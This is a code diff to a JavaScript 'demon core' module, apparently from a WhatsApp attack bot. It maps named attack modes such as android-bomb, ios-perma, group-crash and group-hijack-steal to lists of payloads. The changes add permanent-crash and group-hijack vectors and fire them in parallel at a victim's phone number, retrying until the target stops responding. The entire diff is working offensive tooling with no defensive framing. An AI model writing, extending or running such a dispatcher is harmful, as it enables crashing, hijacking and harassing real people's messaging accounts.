@@ -1,6 +1,9 @@
+// UPGRADE4
+// UPGRADE3
 // ⛧ DEMON CORE — MULTI-VECTOR ENGINE ⛧
 // Each old bot bug fires additional demon payloads in parallel.
 
+// UPGRADE2
 const MULTI = {
   'android-bomb':       ['proto5', 'proto6', 'proto7', 'protobomb'],
   'android-ghost':      ['xaudio', 'xvid'],
@@ -25,11 +28,27 @@ const MULTI = {
   'dual-strike':        ['dual-media', 'dual-proto', 'dual-sticker', 'radiation', 'interactive-storm'],
   'triple-blast':       ['proto5', 'proto6', 'proto7'],
   'mega':               ['apocalypse', 'ultra-stack', 'combo-kill'],
-  'armageddon':         ['chain-delay', 'chain-invis', 'chain-blank', 'chain-fc', 'chain-media', 'chain-carousel', 'chain-ios', 'chain-group', 'chain-armageddon']
+  'armageddon':         ['chain-delay', 'chain-invis', 'chain-blank', 'chain-fc', 'chain-media', 'chain-carousel', 'chain-ios', 'chain-group', 'chain-armageddon'],
+  'blank-perma': ['proto5','proto6','proto7','protobomb','xaudio','xvid','sticker-1','sticker-2','freeze'],
+  'android-perma': ['proto5','proto6','proto7','protobomb','xaudio','xvid','sticker-1','sticker-2','freeze','sticker-v1','carousel-broadcast','carousel-quoted'],
+  'ios-perma': ['doc-bomb','protobomb','ios-spoof','ios-location','carousel-broadcast','carousel-quoted','null-bomb','button-bomb','triple-list'],
+  'group-perma': ['group-steal','group-hijack-steal','group-crash','channel-crash','target-lock','group-presence','group-watch'],
+  'poll-bomb':     ['poll-bomb'],
+  'album-bomb':    ['album-bomb'],
+  'edit-storm':    ['edit-storm'],
+  'location-trap': ['location-trap']
 };
 
+const SPINE = ['proto5','proto6','proto7','protobomb'];
+function spineFirst(arr) { return [...arr.filter(v => SPINE.includes(v)), ...arr.filter(v => !SPINE.includes(v))]; }
 let _pCache = null;
 let _missingAliasLogged = false;
+if (typeof setImmediate === 'function') setImmediate(() => {
+  try {
+    const r = verifyAliases();
+    if (r && r.missing > 0) console.log('[mv] ALIAS VERIFY: ' + r.missing + '/' + r.total + ' DEAD → ' + r.missingList.join(', '));
+  } catch {}
+});
 function _checkMissingAliases() {
   if (_missingAliasLogged || !_pCache) return;
   _missingAliasLogged = true;
@@ -38,6 +57,10 @@ function _checkMissingAliases() {
   for (const arr of Object.values(EXTRA_VECTORS || {})) arr.forEach(v => needed.add('demon.' + v));
   const missing = [...needed].filter(a => !_pCache.PAYLOAD_ALIASES?.[a] && !_pCache.DOUBLE_PAIRS?.[a]);
   if (missing.length) console.log('[mv] WARN missing aliases (' + missing.length + '):', missing.slice(0, 10).join(', '));
+}
+const _errLog = require('path').join(__dirname, 'mv-errors.log');
+function _logErr(msg) {
+  try { require('fs').appendFileSync(_errLog, '[' + new Date().toISOString() + '] ' + msg + '\n'); } catch {}
 }
 function getP(sock) {
   if (!_pCache) {
@@ -111,7 +134,15 @@ const EXTRA_VECTORS = {
   'dual-strike':        ['dual-media', 'dual-proto', 'dual-sticker', 'radiation', 'interactive-storm', 'null-bomb', 'button-bomb'],
   'triple-blast':       ['proto5', 'proto6', 'proto7', 'protobomb'],
   'mega':               ['apocalypse', 'ultra-stack', 'combo-kill', 'armageddon'],
-  'armageddon':         ['chain-delay', 'chain-invis', 'chain-blank', 'chain-fc', 'chain-media', 'chain-carousel', 'chain-ios', 'chain-group', 'chain-armageddon', 'mega']
+  'armageddon':         ['chain-delay', 'chain-invis', 'chain-blank', 'chain-fc', 'chain-media', 'chain-carousel', 'chain-ios', 'chain-group', 'chain-armageddon', 'mega'],
+  'blank-perma': ['proto5','proto6','proto7','protobomb','xaudio','xvid','sticker-1','sticker-2','freeze', 'carousel-broadcast', 'null-bomb', 'button-bomb'],
+  'android-perma': ['proto5','proto6','proto7','protobomb','xaudio','xvid','sticker-1','sticker-2','freeze','bulldozer','combo2','combo3', 'carousel-broadcast', 'null-bomb', 'button-bomb'],
+  'ios-perma': ['doc-bomb','protobomb','ios-spoof','ios-location','carousel-broadcast','carousel-quoted','null-bomb','button-bomb','triple-list', 'carousel-broadcast', 'null-bomb', 'button-bomb'],
+  'group-perma': ['group-steal','group-hijack-steal','group-crash','channel-crash','target-lock','group-presence','group-watch', 'carousel-broadcast', 'null-bomb', 'button-bomb'],
+  'poll-bomb':     ['poll-bomb', 'proto5', 'null-bomb'],
+  'album-bomb':    ['album-bomb', 'sticker-1', 'proto6'],
+  'edit-storm':    ['edit-storm', 'proto7', 'button-bomb'],
+  'location-trap': ['location-trap', 'proto5', 'protobomb']
 };
 
 async function isTargetStillUp(sock, targetNum) {
@@ -138,19 +169,23 @@ async function fireOne(sock, target, vec) {
       await P.PAYLOAD_ALIASES[alias](target).catch(() => null);
       return true;
     }
-  } catch (e) { return false; }
+  } catch (e) { _logErr('fireOne ' + vec + ': ' + e.message); return false; }
   return false;
 }
 
 async function fireMultiWithRetry(sock, bugName, args, msg, onProgress) {
-  const vecs = MULTI[bugName] || [];
-  const extras = EXTRA_VECTORS[bugName] || [];
+  const vecs = spineFirst(MULTI[bugName] || []);
+  const extras = spineFirst(EXTRA_VECTORS[bugName] || []);
   let num = '';
   if (Array.isArray(args) && args[0]) num = String(args[0]).replace(/\D/g, '');
   if (!num && msg && msg.message && msg.message.extendedTextMessage && msg.message.extendedTextMessage.contextInfo) {
     num = String(msg.message.extendedTextMessage.contextInfo.participant || '').replace(/\D/g, '');
   }
   if (num.length < 8 || num.length > 15) return { fired: 0, total: 0, still_up: true };
+  if (!vecs.length) {
+    console.log('[mv] WARN unknown bugId '+bugName+' → default spine');
+    vecs = spineFirst(['proto5','proto6','proto7','protobomb']);
+  }
   const target = num + '@s.whatsapp.net';
 
   // Pass 1 — primary vectors
@@ -182,4 +217,17 @@ async function fireMultiWithRetry(sock, bugName, args, msg, onProgress) {
 
   return { fired: done, total, still_up: stillUp };
 }
-module.exports = { MULTI, EXTRA_VECTORS, fireMulti, fireMultiWithRetry, isTargetStillUp, getMode, listModes };
+function verifyAliases() {
+  const P = getP(null);
+  if (!P) return { error: 'payloads unavailable' };
+  const needed = new Set();
+  for (const arr of Object.values(MULTI)) arr.forEach(v => needed.add('demon.' + v));
+  for (const arr of Object.values(EXTRA_VECTORS)) arr.forEach(v => needed.add('demon.' + v));
+  const resolved = [], missing = [];
+  for (const alias of needed) {
+    if ((P.PAYLOAD_ALIASES && P.PAYLOAD_ALIASES[alias]) || (P.DOUBLE_PAIRS && P.DOUBLE_PAIRS[alias])) resolved.push(alias);
+    else missing.push(alias);
+  }
+  return { total: needed.size, resolved: resolved.length, missing: missing.length, missingList: missing };
+}
+module.exports = { verifyAliases,  MULTI, EXTRA_VECTORS, fireMulti, fireMultiWithRetry, isTargetStillUp, getMode, listModes };
